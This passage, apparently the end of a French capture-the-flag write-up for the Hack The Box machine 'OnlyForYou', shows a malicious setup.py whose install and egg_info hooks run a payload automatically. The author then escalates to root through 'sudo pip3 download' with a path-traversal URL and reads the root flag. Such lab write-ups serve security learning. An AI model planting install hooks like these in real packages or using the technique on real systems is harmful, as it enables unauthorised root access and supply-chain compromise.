+</span></span><span class="line"><span class="cl"><span class="k">class</span> <span class="nc">RunEggInfoCommand</span><span class="p">(</span><span class="n">egg_info</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">    <span class="k">def</span> <span class="nf">run</span><span class="p">(</span><span class="bp">self</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">        <span class="n">RunCommand</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">        <span class="n">egg_info</span><span class="o">.</span><span class="n">run</span><span class="p">(</span><span class="bp">self</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">class</span> <span class="nc">RunInstallCommand</span><span class="p">(</span><span class="n">install</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">    <span class="k">def</span> <span class="nf">run</span><span class="p">(</span><span class="bp">self</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">        <span class="n">RunCommand</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">        <span class="n">install</span><span class="o">.</span><span class="n">run</span><span class="p">(</span><span class="bp">self</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">setup</span><span class="p">(</span>
+</span></span><span class="line"><span class="cl">    <span class="n">name</span> <span class="o">=</span> <span class="s2">&#34;exploitpy&#34;</span><span class="p">,</span>
+</span></span><span class="line"><span class="cl">    <span class="n">version</span> <span class="o">=</span> <span class="s2">&#34;0.0.1&#34;</span><span class="p">,</span>
+</span></span><span class="line"><span class="cl">    <span class="n">license</span> <span class="o">=</span> <span class="s2">&#34;MIT&#34;</span><span class="p">,</span>
+</span></span><span class="line"><span class="cl">    <span class="n">packages</span><span class="o">=</span><span class="n">find_packages</span><span class="p">(),</span>
+</span></span><span class="line"><span class="cl">    <span class="n">cmdclass</span><span class="o">=</span><span class="p">{</span>
+</span></span><span class="line"><span class="cl">        <span class="s1">&#39;install&#39;</span> <span class="p">:</span> <span class="n">RunInstallCommand</span><span class="p">,</span>
+</span></span><span class="line"><span class="cl">        <span class="s1">&#39;egg_info&#39;</span><span class="p">:</span> <span class="n">RunEggInfoCommand</span>
+</span></span><span class="line"><span class="cl">    <span class="p">},</span>
+</span></span><span class="line"><span class="cl"><span class="p">)</span></span></span></code></pre></div><p>j&rsquo;upload dans le home de john, et lance la commande qui se déroule avec succès</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="nf">[john@only4you:~]</span>$ sudo /usr/bin/pip3 download http://127.0.0.1:3000/../../../../../home/john/exploitpy-0.0.1.tar.gz
+</span></span><span class="line"><span class="cl"><span class="nf">Collecting</span> http://127.0.0.1:3000/../../../../../home/john/exploitpy-0.0.1.tar.gz
+</span></span><span class="line"><span class="cl">  <span class="nf">File</span> was already downloaded /home/john/exploitpy-0.0.1.tar.gz
+</span></span><span class="line"><span class="cl"><span class="nf">Successfully</span> downloaded exploitpy
+</span></span></code></pre></div><p>Le flag root est bien copié et lisible par <code>john</code>.</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="nf">[john@only4you:~]</span>$ ls
+</span></span><span class="line"><span class="cl"><span class="nf">exploitpy-0.0.1.tar.gz</span>  root.txt  user.txt
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">[john@only4you:~]</span>$ cat root.txt
+</span></span><span class="line"><span class="cl"><span class="nf">080b10***********************</span>
+</span></span></code></pre></div><figure class="photo" id="fig-22">
+<a class="zoom-in" href="#zoom-22" aria-label="Agrandir l’image"><img src="/img/HTB-OnlyForYou-18_hu_3d8682e4d3eeee45.webp" alt="" width="619" height="493" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-22" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-22"><span>[fermer]</span></a>
+<img src="/img/HTB-OnlyForYou-18.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-OnlyForYou-18.png">Ouvrir le fichier original</a>
+</div></section>
+
+
+  </article>
+</main>
+<footer>
+  <div>
+    <div>
+      <br><span class="theme-info">
+        Propulsé par <a href="https://gohugo.io/">Hugo</a> avec <a href="https://github.com/6r3g/hugo-theme-rfcish">RFCish</a>
+      </span><span class="copyright">6r3g © 2026 </span></div>
+  </div>
+</footer>
+</body>
+</html>
